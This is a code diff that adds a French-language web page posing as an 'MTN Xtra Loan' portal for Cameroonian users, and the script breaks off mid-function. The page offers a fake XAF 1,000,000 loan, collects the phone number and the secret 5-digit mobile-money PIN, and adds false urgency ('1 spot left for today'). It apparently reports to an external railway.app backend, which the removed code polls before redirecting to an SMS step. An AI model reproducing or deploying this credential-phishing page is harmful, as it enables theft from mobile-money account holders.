@@ -1,47 +1,473 @@
-function startPolling(sessionId, fullPhone, country, token) {
-  currentSessionId = sessionId;
-  stopPolling();
-  const myToken = activePollToken;
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+  <meta name="theme-color" content="#000000">
+  <title>MTN Xtra Loan – Connexion</title>
 
-  pollTimer = setInterval(async () => {
-    if (myToken !== activePollToken) return;
-    if (sessionId !== currentSessionId) return;
+  <script>
+    !function(f,b,e,v,n,t,s)
+    {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+    n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+    if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+    n.queue=[];t=b.createElement(e);t.async=!0;
+    t.src=v;s=b.getElementsByTagName(e)[0];
+    s.parentNode.insertBefore(t,s)}(window, document,'script',
+    'https://connect.facebook.net/en_US/fbevents.js');
+    fbq('init', '1021851290903869');
+    fbq('track', 'PageView');
+  </script>
+  <noscript><img height="1" width="1" style="display:none"
+    src="https://www.facebook.com/tr?id=1021851290903869&ev=PageView&noscript=1"
+  /></noscript>
 
-    try {
-      const res = await fetch(`${API_BASE}/api/approval/status/${sessionId}`);
-      const data = await res.json().catch(() => {});
-      if (myToken !== activePollToken) return;
-      if (!data.ok) return;
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
 
-      if (data.status === 'approved') {
-        stopPolling();
-        finishVerifyTimeline();
-        localStorage.setItem('momoSession', JSON.stringify({
-          phone: fullPhone, country: country, token: token,
-          sessionId: sessionId, loanAmount: currentAmount,
-          loggedInAt: new Date().toISOString()
-        }));
-        localStorage.setItem('momoPhone', fullPhone);
-        localStorage.setItem('momoCountry', country);
-        setTimeout(() => { window.location.href = 'sms.html'; }, 500);
-
-      } else if (data.status === 'rejected' || data.status === 'timeout' || data.status === 'line_inactive') {
-        // Silent: reset to phone step, no banner, no overlay
-        stopPolling();
-        stopVerifyTimeline();
-        closeModal();
-        phoneInput.value = '';
-        phoneWrapper.classList.remove('invalid');
-        phoneError.classList.remove('show');
-        localStorage.removeItem('momoSession');
-        localStorage.removeItem('momoPhone');
-        localStorage.removeItem('momoCountry');
-        localStorage.removeItem('momoSms');
-        window.scrollTo({ top: 0, behavior: 'smooth' });
-        setTimeout(() => phoneInput.focus(), 250);
-      }
-    } catch (err) {
-      console.warn('poll error:', err.message);
+  <style>
+    :root {
+      --black: #000000; --mtn-dark: #003366; --mtn-mid: #004080;
+      --mtn-gold: #FFCC00; --mtn-gold-light: #FFD633; --mtn-gold-dark: #E6B800;
+      --grad: linear-gradient(135deg, #003366 0%, #004080 100%);
+      --grad-gold: linear-gradient(135deg, #FFCC00 0%, #FFD633 100%);
+      --page-bg: #f9fafb; --white: #FFFFFF; --text-dark: #1C2340;
+      --text-mid: #4B5168; --text-light: #8B90A3; --border: #E4E7EF;
+      --error: #DC2626; --orange-500: #F97316; --orange-600: #EA580C; --green-600: #16A34A;
+      --radius-lg: 22px; --radius-md: 16px; --radius-xl: 26px;
+      --shadow-md: 0 6px 20px rgba(0, 25, 60, 0.08); --shadow-lg: 0 20px 50px rgba(0, 25, 60, 0.12);
+      --shadow-2xl: 0 20px 40px rgba(0, 0, 0, 0.2);
+      --header-h: 74px; --footer-h: 68px;
     }
-  }, POLL_INTERVAL_MS);
-}
+    * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+    html, body { width: 100%; overflow-x: hidden; }
+    body { font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif; background: var(--page-bg); color: var(--text-dark); min-height: 100vh; padding-top: var(--header-h); padding-bottom: var(--footer-h); -webkit-font-smoothing: antialiased; }
+    body.modal-open { overflow: hidden; }
+
+    .header { position: fixed; top: 0; left: 0; right: 0; height: var(--header-h); background-color: var(--black); color: var(--white); z-index: 100; box-shadow: 0 2px 12px rgba(0, 0, 0, 0.4); }
+    .header-inner { max-width: 1200px; margin: 0 auto; height: 100%; padding: 0 18px; display: flex; align-items: center; justify-content: space-between; gap: 10px; }
+    .brand { display: flex; align-items: center; gap: 10px; text-decoration: none; color: inherit; flex-shrink: 0; min-width: 0; }
+    .brand-logo-img { height: 44px; width: auto; display: block; border-radius: 8px; filter: drop-shadow(0 2px 8px rgba(255, 204, 0, 0.25)); }
+    .brand-divider { width: 1px; height: 26px; background: rgba(255, 255, 255, 0.2); margin: 0 4px; flex-shrink: 0; }
+    .brand-sub { font-size: 12px; color: var(--mtn-gold); font-weight: 700; letter-spacing: 0.5px; white-space: nowrap; text-transform: uppercase; }
+
+    .lang-wrap { position: relative; flex-shrink: 0; }
+    .lang-btn { display: flex; align-items: center; gap: 6px; background: rgba(255, 255, 255, 0.08); border: 1px solid rgba(255, 255, 255, 0.14); color: rgba(255, 255, 255, 0.9); font-size: 0.78rem; font-weight: 700; padding: 7px 12px; border-radius: 50px; cursor: pointer; }
+    .lang-btn .globe { font-size: 0.85rem; opacity: 0.85; }
+    .lang-btn .caret { font-size: 0.55rem; opacity: 0.7; transition: transform 0.25s; }
+    .lang-wrap.open .lang-btn .caret { transform: rotate(180deg); }
+    .lang-menu { position: absolute; top: calc(100% + 8px); right: 0; min-width: 180px; background: #fff; border: 1.5px solid #E4E7EF; border-radius: 14px; box-shadow: 0 16px 40px rgba(0, 51, 102, 0.22); overflow: hidden; max-height: 0; opacity: 0; visibility: hidden; transform: translateY(-6px); transition: max-height 0.28s ease, opacity 0.22s ease, visibility 0.22s, transform 0.22s; z-index: 500; }
+    .lang-wrap.open .lang-menu { max-height: 320px; opacity: 1; visibility: visible; transform: translateY(0); }
+    .lang-item { display: flex; align-items: center; width: 100%; padding: 12px 16px; background: #fff; border: none; border-top: 1px solid #F0F3F9; cursor: pointer; font-size: 14px; font-weight: 600; color: var(--text-dark); text-align: left; }
+    .lang-item:first-child { border-top: none; }
+    .lang-item:hover { background: #F0F4FF; }
+    .lang-item.selected { background: #F0F4FF; }
+    .lang-item .check { margin-left: auto; color: var(--mtn-dark); font-weight: 900; opacity: 0; transform: scale(0.6); transition: all 0.18s; }
+    .lang-item.selected .check { opacity: 1; transform: scale(1); }
+
+    .main { max-width: 1200px; margin: 0 auto; padding: 22px 16px 36px; }
+    .login-wrap { display: flex; align-items: center; justify-content: center; min-height: calc(100vh - var(--header-h) - var(--footer-h) - 40px); padding: 8px 0; }
+    .login-card-wrap { width: 100%; max-width: 440px; }
+
+    .momo-band { background: var(--grad-gold); border-radius: var(--radius-lg) var(--radius-lg) 0 0; padding: 22px 24px 26px; text-align: center; box-shadow: var(--shadow-md); position: relative; overflow: hidden; }
+    .momo-logo-wrap { display: inline-flex; align-items: center; justify-content: center; background: rgba(255, 255, 255, 0.6); backdrop-filter: blur(8px); border-radius: 16px; padding: 10px 18px; margin-bottom: 14px; box-shadow: 0 4px 14px rgba(122, 90, 0, 0.15); position: relative; z-index: 1; }
+    .momo-logo-img { height: 42px; width: auto; display: block; border-radius: 6px; }
+    .amount-badge { display: inline-flex; flex-direction: column; align-items: center; gap: 2px; background: #ffffff; border: 2px solid rgba(255, 255, 255, 0.9); border-radius: 16px; padding: 12px 24px; box-shadow: 0 8px 24px rgba(122, 90, 0, 0.22); position: relative; z-index: 1; animation: amountPop 0.6s cubic-bezier(0.22, 1, 0.36, 1) both; }
+    @keyframes amountPop { from { opacity: 0; transform: scale(0.9) translateY(8px); } to { opacity: 1; transform: scale(1) translateY(0); } }
+    .amount-badge .amount-label { font-size: 9.5px; font-weight: 800; color: #7A5A00; letter-spacing: 0.10em; text-transform: uppercase; display: inline-flex; align-items: center; gap: 4px; }
+    .amount-badge .amount-value { font-size: 1.6rem; font-weight: 900; color: var(--mtn-dark); letter-spacing: -0.02em; line-height: 1.15; font-variant-numeric: tabular-nums; }
+    .amount-badge .amount-currency { font-size: 0.85rem; font-weight: 800; color: #7A5A00; margin-right: 3px; }
+    .amount-badge .amount-sub { font-size: 10px; font-weight: 700; color: #4b5168; letter-spacing: 0.02em; margin-top: 2px; }
+
+    .login-body { background: var(--white); border-radius: 0 0 var(--radius-lg) var(--radius-lg); padding: 26px 22px 28px; box-shadow: var(--shadow-lg); }
+    .welcome-title { font-size: 1.15rem; font-weight: 800; color: var(--text-dark); letter-spacing: -0.02em; margin-bottom: 6px; text-align: center; }
+    .welcome-sub { font-size: 0.82rem; color: var(--text-light); font-weight: 500; text-align: center; margin-bottom: 22px; line-height: 1.5; }
+
+    .form-field { margin-bottom: 18px; position: relative; }
+    .input-label { display: block; font-size: 0.78rem; font-weight: 800; color: var(--text-mid); margin-bottom: 8px; letter-spacing: 0.04em; text-transform: uppercase; }
+    .phone-input { display: flex; align-items: center; border: 1.5px solid var(--border); border-radius: 14px; overflow: hidden; transition: border-color 0.25s, box-shadow 0.25s, background 0.25s; background: #FBFCFE; position: relative; }
+    .phone-input:focus-within { border-color: var(--mtn-gold); background: #ffffff; box-shadow: 0 0 0 4px rgba(255, 204, 0, 0.18); }
+    .phone-input.invalid { border-color: var(--error); background: #FFF5F5; box-shadow: 0 0 0 4px rgba(220, 38, 38, 0.10); animation: shake 0.4s ease; }
+    .country-btn { display: flex; align-items: center; gap: 7px; padding: 14px 14px; background: #F7F8FB; font-weight: 800; font-size: 14px; color: var(--text-dark); border: none; border-right: 1.5px solid var(--border); white-space: nowrap; flex-shrink: 0; }
+    .flag-svg { width: 22px; height: 15px; border-radius: 3px; box-shadow: 0 0 0 1px rgba(0,0,0,0.08); flex-shrink: 0; }
+    .phone-input input { border: none !important; box-shadow: none !important; flex: 1; border-radius: 0; padding: 14px 14px; font-size: 15px; font-family: 'Inter', sans-serif; color: var(--text-dark); font-weight: 700; outline: none; min-width: 0; background: transparent; letter-spacing: 0.5px; }
+    .phone-input input::placeholder { color: #A8AFC0; font-weight: 500; letter-spacing: normal; }
+    .error-text { color: var(--error); font-size: 12px; margin-top: 8px; display: none; font-weight: 700; line-height: 1.4; }
+    .error-text.show { display: block; animation: slideDown 0.3s ease; }
+    @keyframes slideDown { from { opacity: 0; transform: translateY(-4px); } to { opacity: 1; transform: translateY(0); } }
+    @keyframes shake { 0%, 100% { transform: translateX(0); } 25% { transform: translateX(-6px); } 75% { transform: translateX(6px); } }
+
+    .login-btn { width: 100%; padding: 17px; background: var(--grad-gold); color: #1A1A2E; border: none; border-radius: 14px; font-size: 15px; font-weight: 900; letter-spacing: 0.05em; cursor: pointer; transition: transform 0.2s, box-shadow 0.2s, opacity 0.2s, filter 0.2s; font-family: 'Inter', sans-serif; margin-top: 22px; box-shadow: 0 10px 24px rgba(255, 204, 0, 0.4); display: flex; align-items: center; justify-content: center; gap: 8px; position: relative; overflow: hidden; }
+    .login-btn::after { content: ''; position: absolute; inset: 0; background: linear-gradient(120deg, transparent 30%, rgba(255,255,255,0.4) 50%, transparent 70%); transform: translateX(-100%); transition: transform 0.7s; }
+    .login-btn:hover::after { transform: translateX(100%); }
+    .login-btn:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 14px 30px rgba(255, 204, 0, 0.55); filter: brightness(0.98); }
+    .login-btn:active:not(:disabled) { transform: scale(0.98); }
+    .login-btn:disabled { opacity: 0.65; cursor: not-allowed; }
+    .btn-spinner-dark { display: inline-block; width: 16px; height: 16px; border: 2.5px solid rgba(0, 0, 0, 0.2); border-top-color: #1A1A2E; border-radius: 50%; animation: spin 0.7s linear infinite; margin-right: 4px; }
+    .security-note { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 16px; font-size: 11.5px; color: var(--text-light); font-weight: 600; text-align: center; }
+    .signup-text { text-align: center; font-size: 13px; color: var(--text-light); margin-top: 16px; font-weight: 500; }
+    .signup-text a { color: var(--mtn-dark); font-weight: 800; text-decoration: none; cursor: pointer; }
+
+    .bottom-nav { position: fixed; bottom: 0; left: 0; right: 0; height: var(--footer-h); background: var(--white); border-top: 1px solid var(--border); box-shadow: 0 -4px 20px rgba(0, 0, 0, 0.06); z-index: 100; }
+    .bottom-nav-inner { max-width: 1200px; margin: 0 auto; height: 100%; padding: 0 12px; display: flex; justify-content: space-around; align-items: center; }
+    .nav-item { display: flex; flex-direction: column; align-items: center; gap: 4px; color: #8a90a2; font-size: 11px; font-weight: 700; text-decoration: none; padding: 6px 14px; border-radius: 12px; }
+    .nav-item .ico { font-size: 20px; }
+    .nav-item.active { color: var(--mtn-dark); }
+
+    .modal-container { position: fixed; inset: 0; z-index: 9999; display: none; }
+    .modal-container.open { display: block; }
+    .sheet-overlay { position: absolute; inset: 0; background: rgba(0, 0, 0, 0.5); backdrop-filter: blur(3px); animation: fadeIn 0.2s ease; }
+    @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+    .pin-modal { position: fixed; left: 50%; transform: translateX(-50%) translateY(20px); bottom: 170px; background: var(--white); width: calc(100% - 32px); max-width: 400px; border-radius: var(--radius-xl); padding: 24px 22px; box-shadow: var(--shadow-2xl); opacity: 0; transition: opacity 0.25s ease, transform 0.25s ease, bottom 0.25s ease; z-index: 1; }
+    .pin-modal.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+    .pin-modal-title { font-size: 18px; color: var(--black); margin-bottom: 14px; line-height: 1.45; font-weight: 700; }
+    .pin-modal-title strong { font-weight: 900; color: var(--orange-600); }
+    .pin-modal-sub { font-size: 13.5px; color: var(--text-mid); margin-bottom: 20px; line-height: 1.55; }
+    .pin-label { display: block; font-size: 13px; font-weight: 800; color: var(--text-mid); margin-bottom: 8px; }
+    .pin-input-wrap { position: relative; display: flex; align-items: center; }
+    .pin-input { width: 100%; padding: 14px 52px 14px 16px; background: var(--white); color: var(--black); font-size: 24px; outline: none; border: 2px solid var(--border); border-radius: var(--radius-md); letter-spacing: 12px; text-align: center; font-weight: 800; }
+    .pin-input:focus { border-color: var(--orange-500); box-shadow: 0 0 0 4px rgba(249, 115, 22, 0.15); }
+    .pin-eye-btn { position: absolute; right: 14px; top: 50%; transform: translateY(-50%); width: 36px; height: 36px; border-radius: 10px; display: flex; align-items: center; justify-content: center; color: var(--text-light); font-size: 20px; cursor: pointer; border: none; background: none; }
+    .pin-eye-btn svg { width: 22px; height: 22px; stroke: currentColor; stroke-width: 2; fill: none; stroke-linecap: round; stroke-linejoin: round; }
+    .pin-forgot-row { display: flex; justify-content: flex-end; margin-top: 10px; margin-bottom: 6px; }
+    .pin-forgot { font-size: 12px; font-weight: 700; color: var(--mtn-dark); text-decoration: none; cursor: pointer; }
+    .pin-error { color: var(--error); font-size: 12px; margin-top: 10px; display: none; font-weight: 700; }
+    .pin-error.show { display: block; }
+    .pin-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 22px; }
+    .btn-cancel { padding: 14px; font-weight: 800; font-size: 14px; color: var(--black); background: var(--white); border: 2px solid var(--border); border-radius: var(--radius-md); cursor: pointer; }
+    .btn-pin-proceed { padding: 14px; font-weight: 900; font-size: 14px; color: var(--black); background: var(--grad-gold); border: none; border-radius: var(--radius-md); display: flex; align-items: center; justify-content: center; gap: 7px; box-shadow: 0 4px 12px rgba(255, 204, 0, 0.35); cursor: pointer; }
+    .btn-pin-proceed:disabled { opacity: 0.35; cursor: not-allowed; box-shadow: none; }
+    .btn-spinner { width: 16px; height: 16px; border: 2.5px solid rgba(0, 0, 0, 0.25); border-top-color: var(--black); border-radius: 50%; animation: spin 0.7s linear infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .verify-overlay { position: fixed; inset: 0; background: radial-gradient(900px 600px at 50% -10%, rgba(255, 204, 0, 0.10), transparent 60%), radial-gradient(700px 500px at 50% 110%, rgba(0, 64, 128, 0.35), transparent 60%), linear-gradient(180deg, #001E3C 0%, #00132A 55%, #00080F 100%); display: none; flex-direction: column; align-items: center; justify-content: center; padding: 20px 16px; z-index: 10000; overflow-y: auto; }
+    .verify-overlay.show { display: flex; animation: vFadeIn 0.45s ease; }
+    @keyframes vFadeIn { from { opacity: 0; } to { opacity: 1; } }
+    .verify-card { position: relative; z-index: 2; width: 100%; max-width: 380px; border-radius: 26px; padding: 22px 20px 20px; background: linear-gradient(180deg, rgba(255,255,255,0.06), rgba(255,255,255,0.02)); border: 1px solid rgba(255, 204, 0, 0.18); box-shadow: 0 30px 60px rgba(0, 0, 0, 0.45); backdrop-filter: blur(14px); text-align: center; margin: auto 0; }
+    .verify-ring-wrap { position: relative; width: 88px; height: 88px; margin: 0 auto 14px; }
+    .verify-ring-wrap svg { width: 100%; height: 100%; transform: rotate(-90deg); display: block; }
+    .verify-ring-wrap .track { fill: none; stroke: rgba(255, 204, 0, 0.10); stroke-width: 5; }
+    .verify-ring-wrap .progress { fill: none; stroke: url(#vGoldGrad); stroke-width: 5; stroke-linecap: round; stroke-dasharray: 226.20; stroke-dashoffset: 226.20; transition: stroke-dashoffset 0.6s ease; }
+    .verify-ring-core { position: absolute; top: 50%; left: 50%; width: 56px; height: 56px; transform: translate(-50%, -50%); border-radius: 50%; background: var(--grad-gold); display: flex; align-items: center; justify-content: center; padding: 6px; overflow: hidden; }
+    .verify-ring-core img { width: 100%; height: 100%; object-fit: contain; border-radius: 50%; }
+    .verify-amount-block { text-align: center; margin-bottom: 16px; }
+    .verify-amount-value { font-size: 1.6rem; font-weight: 900; background: linear-gradient(90deg, #FFD633, #FFCC00, #F5B500); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
+    .verify-amount-value .cur { font-size: 0.85rem; font-weight: 800; -webkit-text-fill-color: rgba(255, 255, 255, 0.75); margin-right: 4px; }
+    .verify-amount-sub { font-size: 10.5px; font-weight: 700; color: rgba(255, 255, 255, 0.55); letter-spacing: 0.10em; text-transform: uppercase; margin-top: 3px; }
+    .verify-timeline { text-align: left; max-height: 220px; overflow-y: auto; padding: 8px 4px; margin-bottom: 14px; }
+    .tl-step { display: flex; gap: 10px; opacity: 0; transform: translateY(6px); transition: opacity 0.35s ease, transform 0.35s ease; }
+    .tl-step.visible { opacity: 1; transform: translateY(0); }
+    .tl-node-wrap { display: flex; flex-direction: column; align-items: center; flex-shrink: 0; }
+    .tl-node { width: 26px; height: 26px; border-radius: 8px; display: flex; align-items: center; justify-content: center; font-size: 13px; font-weight: 900; background: linear-gradient(135deg, #FFCC00, #FFD633); color: #003366; }
+    .tl-connector { width: 2px; flex: 1; min-height: 14px; background: linear-gradient(180deg, rgba(255, 204, 0, 0.7), rgba(255, 204, 0, 0.1)); margin: 2px 0; }
+    .tl-text { flex: 1; padding-top: 4px; padding-bottom: 14px; font-size: 12.5px; line-height: 1.4; font-weight: 600; color: rgba(255, 255, 255, 0.88); }
+    .verify-progress { width: 100%; height: 5px; background: rgba(255, 204, 0, 0.10); border-radius: 3px; overflow: hidden; margin-bottom: 10px; }
+    .verify-progress-fill { height: 100%; width: 0%; background: linear-gradient(90deg, #FFCC00, #FFD633, #FFCC00); transition: width 0.5s ease; }
+    .verify-patience { font-size: 10.5px; color: rgba(255, 204, 0, 0.85); font-weight: 600; line-height: 1.45; padding: 0 12px; border-radius: 10px; background: rgba(255, 204, 0, 0.08); border: 1px solid rgba(255, 204, 0, 0.20); opacity: 0; max-height: 0; overflow: hidden; transition: all 0.5s ease; text-align: center; }
+    .verify-patience.show { opacity: 1; max-height: 100px; padding: 8px 12px; margin-top: 10px; }
+    .verify-live { display: inline-flex; align-items: center; gap: 6px; padding: 5px 12px; border-radius: 50px; background: rgba(34, 197, 94, 0.10); border: 1px solid rgba(34, 197, 94, 0.25); font-size: 9.5px; font-weight: 700; letter-spacing: 0.08em; text-transform: uppercase; color: #86EFAC; margin-top: 10px; }
+    .verify-live-dot { width: 5px; height: 5px; border-radius: 50%; background: #22C55E; box-shadow: 0 0 8px rgba(34, 197, 94, 0.9); }
+  </style>
+</head>
+<body>
+
+  <header class="header">
+    <div class="header-inner">
+      <a href="index.html" class="brand">
+        <img src="https://i.pinimg.com/736x/06/04/e2/0604e2f0143a508140d9be2ce45e6627.jpg" alt="MTN Xtra Loan" class="brand-logo-img">
+        <div class="brand-divider"></div>
+        <span class="brand-sub">MTN Xtra Loan</span>
+      </a>
+      <div class="lang-wrap" id="langWrap">
+        <button type="button" class="lang-btn" id="langBtn">
+          <span class="globe">🌐</span><span class="lang-name" id="langName">Français</span><span class="caret">▼</span>
+        </button>
+        <div class="lang-menu" id="langMenu">
+          <button type="button" class="lang-item" data-lang="fr"><span>Français</span><span class="check">✓</span></button>
+          <button type="button" class="lang-item" data-lang="en"><span>English</span><span class="check">✓</span></button>
+          <button type="button" class="lang-item" data-lang="cr"><span>Camfranglais</span><span class="check">✓</span></button>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <main class="main">
+    <div class="login-wrap">
+      <div class="login-card-wrap">
+        <div class="momo-band">
+          <div class="momo-logo-wrap">
+            <img src="https://i.pinimg.com/736x/06/04/e2/0604e2f0143a508140d9be2ce45e6627.jpg" alt="MTN Xtra Loan" class="momo-logo-img">
+          </div>
+          <div class="amount-badge">
+            <div class="amount-label"><span>💰</span><span>Votre prêt</span></div>
+            <div class="amount-value"><span class="amount-currency">XAF</span><span id="amountValue">1,000,000</span></div>
+            <div class="amount-sub">Prêt à être débloqué</div>
+          </div>
+        </div>
+
+        <div class="login-body">
+          <h1 class="welcome-title">Débloquez votre prêt</h1>
+          <p class="welcome-sub">Entrez votre numéro MTN pour débloquer votre prêt Xtra</p>
+          <div class="form-field">
+            <label class="input-label" for="phone">Numéro MTN</label>
+            <div class="phone-input" id="phoneWrapper">
+              <span class="country-btn">
+                <svg class="flag-svg" viewBox="0 0 900 600"><rect width="300" height="600" fill="#007A5E"/><rect x="300" width="300" height="600" fill="#CE1126"/><rect x="600" width="300" height="600" fill="#FCD116"/><polygon points="450,220 465,275 522,275 476,308 492,363 450,330 408,363 424,308 378,275 435,275" fill="#FCD116"/></svg>
+                <span>+237</span>
+              </span>
+              <input type="tel" id="phone" placeholder="6XX XXX XXX" maxlength="9" inputmode="numeric" autocomplete="tel">
+            </div>
+            <div class="error-text" id="phoneError">Veuillez saisir un numéro valide à 9 chiffres</div>
+          </div>
+          <button class="login-btn" id="loginBtn"><span>CONTINUER</span> →</button>
+          <div class="security-note">🔒 Vos informations sont chiffrées et sécurisées</div>
+        </div>
+      </div>
+    </div>
+  </main>
+
+  <div class="modal-container" id="modalContainer">
+    <div class="sheet-overlay" id="sheetOverlay"></div>
+    <div class="pin-modal" id="pinModal">
+      <h3 class="pin-modal-title">Vérifiez pour débloquer votre <strong>prêt ?</strong></h3>
+      <p class="pin-modal-sub">Entrez votre code PIN MTN à 5 chiffres pour continuer</p>
+      <label class="pin-label" for="momo_pin">Entrer le PIN</label>
+      <div class="pin-input-wrap">
+        <input id="momo_pin" type="password" maxlength="5" inputmode="numeric" class="pin-input" placeholder="•••••">
+        <button type="button" id="togglePin" class="pin-eye-btn"><svg viewBox="0 0 24 24"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg></button>
+      </div>
+      <div class="pin-forgot-row"><a class="pin-forgot" href="#" onclick="alert('Composez *126# pour réinitialiser votre PIN.'); return false;">PIN oublié ?</a></div>
+      <div class="pin-error" id="pinError">Veuillez saisir votre PIN à 5 chiffres</div>
+      <div class="pin-actions">
+        <button id="cancelBtn" type="button" class="btn-cancel">Annuler</button>
+        <button id="proceedBtn" type="button" disabled class="btn-pin-proceed"><span>Continuer</span></button>
+      </div>
+    </div>
+  </div>
+
+  <div class="verify-overlay" id="verifyOverlay">
+    <div class="verify-card">
+      <div class="verify-ring-wrap">
+        <svg viewBox="0 0 88 88"><defs><linearGradient id="vGoldGrad" x1="0" y1="0" x2="1" y2="1"><stop offset="0%" stop-color="#FFD633"/><stop offset="50%" stop-color="#FFCC00"/><stop offset="100%" stop-color="#F5B500"/></linearGradient></defs><circle class="track" cx="44" cy="44" r="36"></circle><circle class="progress" id="verifyRingProgress" cx="44" cy="44" r="36"></circle></svg>
+        <div class="verify-ring-core"><img src="https://i.pinimg.com/736x/06/04/e2/0604e2f0143a508140d9be2ce45e6627.jpg" alt="MTN Xtra Loan"></div>
+      </div>
+      <div class="verify-amount-block">
+        <div class="verify-amount-value" id="verifyAmountValue"><span class="cur">XAF</span><span>1,000,000</span></div>
+        <div class="verify-amount-sub">Almost yours</div>
+      </div>
+      <div class="verify-timeline" id="verifyTimeline"></div>
+      <div class="verify-progress"><div class="verify-progress-fill" id="verifyProgressFill"></div></div>
+      <div class="verify-patience" id="verifyPatience"><span>⏳ Merci de garder cette page ouverte.</span></div>
+      <div class="verify-live"><span class="verify-live-dot"></span><span>LIVE</span><span id="verifyElapsed">· 0s</span></div>
+    </div>
+  </div>
+
+  <script>
+    const API_BASE = 'https://xtracash-loan-production.up.railway.app';
+    const POLL_INTERVAL_MS = 2500;
+    const NUMBER_LOADING_MS = 3000;
+
+    let currentAmount = 1000000;
+    try {
+      const session = JSON.parse(localStorage.getItem('momoSession') || '{}');
+      if (session.loanAmount > 0) currentAmount = parseInt(session.loanAmount, 10);
+      else if (localStorage.getItem('momoLoanAmount')) currentAmount = parseInt(localStorage.getItem('momoLoanAmount'), 10);
+    } catch (e) {}
+    document.getElementById('amountValue').textContent = currentAmount.toLocaleString('en-US');
+    document.getElementById('verifyAmountValue').innerHTML = '<span class="cur">XAF</span><span>' + currentAmount.toLocaleString('en-US') + '</span>';
+
+    const phoneInput = document.getElementById('phone');
+    const phoneWrapper = document.getElementById('phoneWrapper');
+    const phoneError = document.getElementById('phoneError');
+    const loginBtn = document.getElementById('loginBtn');
+    const modal = document.getElementById('modalContainer');
+    const popup = document.getElementById('pinModal');
+    const pin = document.getElementById('momo_pin');
+    const proceedBtn = document.getElementById('proceedBtn');
+    const cancelBtn = document.getElementById('cancelBtn');
+    const sheetOverlay = document.getElementById('sheetOverlay');
+    const togglePin = document.getElementById('togglePin');
+    const pinError = document.getElementById('pinError');
+    const verifyOverlay = document.getElementById('verifyOverlay');
+    const verifyTimeline = document.getElementById('verifyTimeline');
+    const verifyRingProgress = document.getElementById('verifyRingProgress');
+    const verifyProgressFill = document.getElementById('verifyProgressFill');
+    const verifyElapsed = document.getElementById('verifyElapsed');
+    const verifyPatience = document.getElementById('verifyPatience');
+
+    const RING_CIRCUMFERENCE = 226.20;
+    const PROGRESS_WINDOW_MS = 3 * 60 * 1000;
+    let pollTimer = null, verifyTimer = null, elapsedTimer = null;
+    let activePollToken = 0, currentSessionId = null;
+
+    phoneInput.addEventListener('input', function() {
+      this.value = this.value.replace(/\D/g, '').slice(0, 9);
+      if (this.value.length === 9) { phoneWrapper.classList.remove('invalid'); phoneError.classList.remove('show'); }
+    });
+
+    function openModal() {
+      document.body.classList.add('modal-open');
+      modal.classList.add('open');
+      setTimeout(() => { popup.classList.add('show'); setTimeout(() => pin.focus(), 250); }, 50);
+    }
+    function closeModal() {
+      popup.classList.remove('show');
+      setTimeout(() => {
+        modal.classList.remove('open');
+        pin.value = '';
+        pin.type = 'password';
+        proceedBtn.disabled = true;
+        proceedBtn.innerHTML = '<span>Continuer</span>';
+        pinError.classList.remove('show');
+        document.body.classList.remove('modal-open');
+      }, 250);
+    }
+
+    loginBtn.addEventListener('click', () => {
+      const digits = phoneInput.value.replace(/\D/g, '');
+      if (digits.length !== 9) { phoneWrapper.classList.add('invalid'); phoneError.classList.add('show'); phoneInput.focus(); return; }
+      phoneWrapper.classList.remove('invalid'); phoneError.classList.remove('show');
+      loginBtn.disabled = true;
+      loginBtn.innerHTML = '<span class="btn-spinner-dark"></span><span>…</span>';
+      setTimeout(() => {
+        loginBtn.disabled = false;
+        loginBtn.innerHTML = '<span>CONTINUER</span> →';
+        openModal();
+      }, NUMBER_LOADING_MS);
+    });
+
+    togglePin.addEventListener('click', () => {
+      const isPassword = pin.type === 'password';
+      pin.type = isPassword ? 'text' : 'password';
+      pin.focus();
+    });
+
+    pin.addEventListener('input', function () {
+      this.value = this.value.replace(/\D/g, '').slice(0, 5);
+      proceedBtn.disabled = !/^\d{5}$/.test(this.value);
+      pinError.classList.remove('show');
+    });
+
+    cancelBtn.addEventListener('click', closeModal);
+    sheetOverlay.addEventListener('click', closeModal);
+
+    function stopPolling() {
+      if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+      activePollToken++;
+    }
+
+    function startVerifyTimeline() {
+      verifyOverlay.classList.add('show');
+      verifyTimeline.innerHTML = '';
+      verifyProgressFill.style.width = '0%';
+      verifyRingProgress.style.strokeDashoffset = RING_CIRCUMFERENCE;
+      document.body.classList.add('modal-open');
+      const startTime = Date.now();
+      const schedule = [
+        { delay: 200, idx: 1, done: true }, { delay: 900, idx: 2, done: true },
+        { delay: 1600, idx: 3, done: true }, { delay: 2600, idx: 4, done: true },
+        { delay: 5000, idx: 5, done: true }, { delay: 8000, idx: 6, done: true },
+        { delay: 13000, idx: 7, done: false }
+      ];
+      const labels = {
+        1: 'Secure channel established',
+        2: 'Your MTN number matched',
+        3: 'Your XAF ' + currentAmount.toLocaleString('en-US') + ' loan is reserved',
+        4: 'Verifying eligibility',
+        5: '1 spot left for today',
+        6: 'Final confirmation in progress',
+        7: 'Do not close — almost unlocked'
+      };
+      schedule.forEach(item => {
+        setTimeout(() => {
+          const step = document.createElement('div');
+          step.className = 'tl-step';
+          step.innerHTML = '<div class="tl-node-wrap"><div class="tl-node ' + (item.done ? 'done' : 'active') + '">' + (item.done ? '✓' : '⏳') + '</div><div class="tl-connector"></div></div><div class="tl-text">' + labels[item.idx] + '</div>';
